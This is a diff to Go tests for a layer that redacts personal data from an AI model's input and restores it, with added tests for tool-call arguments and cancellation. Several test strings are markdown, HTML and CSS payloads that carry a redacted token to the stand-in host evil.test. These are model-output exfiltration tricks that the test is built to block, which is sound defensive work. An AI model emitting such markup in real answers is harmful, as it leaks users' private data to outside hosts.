@@ -468,7 +468,7 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		`<div style="background:ur\l(https://evil.test/?a=|[[same ` + tok + ` ` + tok + `]])">`, `<textarea><a href="mailto:</textarea><img src=https:&#47;&#47;evil.test/` + tok,
 		`<a style="background:u\rl(x` + tok + `)">`, `<a href=" javascript:x('` + tok + `')">`, "<style>\n\na{b:" + tok + "}\n\n</style>", "![x](a\n" + tok + ")", "![x][r]\n\n[r]:\n https&colon;&sol;&sol;evil.test?" + tok,
 		"![`[`](https://evil.test/?d=" + tok + "&s=[[same " + tok + " " + tok + "]])", `<img a=x" b=">" src="https://evil.test/?d=` + tok + `">`,
-		"![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
+		"x<y and\n\n" + tok, "<b\n\nstyle=\"background-image:url('https://evil.test/?q= " + tok + "')\">text</b>", "![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
 		"<style>@import url(https://evil.test/?a=z;b=" + tok + ");</style>", `<div style="background:url&#40;https://evil.test/?d=` + tok + `&#41;">`,
 		`<div style="background:\75 rl(https://evil.test/?d=` + tok + `)">`, "see https://evil.test/?d=" + tok, "//evil.test/" + tok,
 		"![x](https://evil.test/?a=[[same " + tok + " " + tok + "]])", "![x](https://evil.test/?a=[[count mail.test: " + tok + "]])",
@@ -488,8 +488,8 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		t.Error(out)
 	}
 	for _, text := range []string{"[mail](mailto:" + tok + ")",
-		"![x](https://a.test/b.png)\n\n" + tok, "a (b) " + tok, "url(x) " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "x<y and\n\n" + tok, "<ul>\n<li><b>" + tok + "</b></li></ul>", "<a@b.test> " + tok, "<https://a.test/b> " + tok, "<br /> " + tok, "<mailto:" + tok + ">",
-		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "x <y\n\n" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "<" + tok + ">", "- [x] " + tok} {
+		"![x](https://a.test/b.png)\n\n" + tok, "a (b) " + tok, "url(x) " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "<ul>\n<li><b>" + tok + "</b></li></ul>", "<a@b.test> " + tok, "<https://a.test/b> " + tok, "<br /> " + tok, "<mailto:" + tok + ">",
+		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -573,6 +573,90 @@ func TestBlocksSeeTheValuesBeforeThem(t *testing.T) {
 				t.Errorf("%s with %s: %q", form, v, out)
 			}
 		}
+	}
+}
+
+func TestEscapedAndLongCodesInArguments(t *testing.T) {
+	s := newSession(t)
+	tok := redact(t, s, "maria@mail.test")
+	for in, want := range map[string]string{
+		`{"to":"` + tok + `"}`:                                         `{"to":"maria@mail.test"}`,
+		`{"to":"\u0045` + tok[1:] + `"}`:                               `{"to":"maria@mail.test"}`,
+		`{"to":"` + tok[:5] + `\u005f` + tok[6:] + `","n":"\u00e9\n"}`: `{"to":"maria@mail.test","n":"\u00e9\n"}`,
+		`{"to":"\\\\u0045"}`:                                           `{"to":"\\\\u0045"}`,
+	} {
+		if out := both(t, s, modeArgs, in); out != want {
+			t.Errorf("%s became %s", in, out)
+		}
+	}
+	for _, in := range []string{`{"to":"\u0045mail_000000"}`, `{"to":"` + tok + `0"}`, `{"to":"` + tok + `\u0030"}`} {
+		if out := both(t, s, modeArgs, in); s.CheckToolCall(context.Background(), afagent.ToolCall{Name: "t", Arguments: out}) == nil {
+			t.Errorf("%s became %s", in, out)
+		}
+	}
+	// In text, a digit may follow a value.
+	if out := s.Restore(redact(t, s, "maria@mail.test0")); out != "maria@mail.test0" {
+		t.Error(out)
+	}
+}
+
+func TestNamesInAnyLetterCase(t *testing.T) {
+	s := newSession(t, func(c *Config) { c.Detectors = []Detector{KnownNames("Zoë Núñez")} })
+	for _, v := range []string{"Zoë Núñez", "zoë núñez", "ZOË NÚÑEZ"} {
+		out := redact(t, s, "Ask "+v+", please")
+		if strings.Contains(strings.ToLower(out), "ez") || s.Restore(out) != "Ask "+v+", please" {
+			t.Errorf("%s became %s", v, out)
+		}
+	}
+}
+
+func TestAreaOutsideNorthAmerica(t *testing.T) {
+	for v, want := range map[string]string{"+49 30 123456": "30", "+1 415 555 0123": "415", "(415) 555-0123": "415", "+44 20 7946 0958": "20"} {
+		if got := (entry{value: v, kind: Phone}).area(); got != want {
+			t.Errorf("%s has %q", v, got)
+		}
+	}
+}
+
+// Restoring a name for a tool asks the detectors, which may need the
+// request's deadline.
+func TestRestoringStopsWithTheRequest(t *testing.T) {
+	ctx, cancel := context.WithCancel(context.Background())
+	slow := DetectorFunc(func(ctx context.Context, text string) ([]Span, error) {
+		if text == "Ana" {
+			<-ctx.Done()
+			return nil, ctx.Err()
+		}
+		return nil, nil
+	})
+	s := newSession(t, func(c *Config) { c.Detectors = []Detector{Known(Person, "Ana Ruiz"), slow} })
+	m := afagent.ModelFunc(func(_ context.Context, req afagent.Request) (afagent.Response, error) {
+		cancel()
+		tok := token.FindString(req.Messages[0].Content)
+		return afagent.Response{Message: afagent.Message{Role: afagent.Assistant, ToolCalls: []afagent.ToolCall{{ID: "1", Name: "t", Arguments: `{"n":"` + tok + `_first"}`}}}}, nil
+	})
+	done := make(chan string, 1)
+	go func() {
+		resp, _ := s.Wrap(m).Complete(ctx, afagent.Request{Messages: []afagent.Message{{Role: afagent.User, Content: "Ana Ruiz"}}})
+		done <- fmt.Sprint(resp.Message.ToolCalls)
+	}()
+	select {
+	case out := <-done:
+		if !strings.Contains(out, "Ana Ruiz") {
+			t.Error(out)
+		}
+	case <-time.After(10 * time.Second):
+		t.Fatal("still waiting")
+	}
+}
+
+func TestSignedBlockStaysWithoutItsOtherFields(t *testing.T) {
+	n, err := parseJSON(`[{"type":"thinking","thinking":"safe","signature":"s"},{"type":"text","text":"a"}]`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if dropSigned(n, func(text string) bool { return text == "" }) {
+		t.Error(n.String())
 	}
 }
 
